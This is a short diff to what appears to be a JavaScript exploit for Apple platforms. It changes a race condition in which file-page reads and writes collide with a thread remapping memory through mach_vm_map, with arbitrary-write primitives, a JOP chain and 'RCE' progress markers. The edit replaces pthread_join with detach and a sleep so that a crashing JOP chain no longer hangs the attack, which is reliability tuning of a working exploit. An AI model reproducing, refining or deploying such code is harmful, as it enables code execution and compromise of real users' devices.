@@ -987,8 +987,10 @@
       uwrite64(_marker_surface + 0x3F18n, 0x5243453200000000n + try_idx); // "RCE2"+try_idx
       // Main thread writes to file pages (VFS race with thread's OVERWRITE)
       let w = pwritev(read_fd, iov, 1n, 0x3f00n);
-      // Wait for tcall thread to finish mach_vm_map
-      fcall(PTHREAD_JOIN, race_thread, 0n);
+      // Give the tcall thread time to run (500us nanosleep + overhead)
+      // Don't use pthread_join — if the JOP chain crashes, join blocks forever
+      fcall(PTHREAD_DETACH, race_thread);
+      usleep(2000n); // 2ms — enough for nanosleep(500us) + mach_vm_map
       uwrite64(_marker_surface + 0x3F18n, 0x5243453300000000n + try_idx); // "RCE3"+try_idx
       // Restore original mapping
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
@@ -1041,8 +1043,9 @@
       let race_thread = spawn_overwrite_thread(mo, mo_offset);
       // Main thread reads from file pages (VFS race with thread's OVERWRITE)
       preadv(write_fd, iov, 1n, 0x3f00n);
-      // Wait for tcall thread to finish
-      fcall(PTHREAD_JOIN, race_thread, 0n);
+      // Don't use pthread_join — if the JOP chain crashes, join blocks forever
+      fcall(PTHREAD_DETACH, race_thread);
+      usleep(2000n); // 2ms — enough for nanosleep(500us) + mach_vm_map
       // Re-map pc_address back to original physical page
       kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
       if (kr != KERN_SUCCESS) {
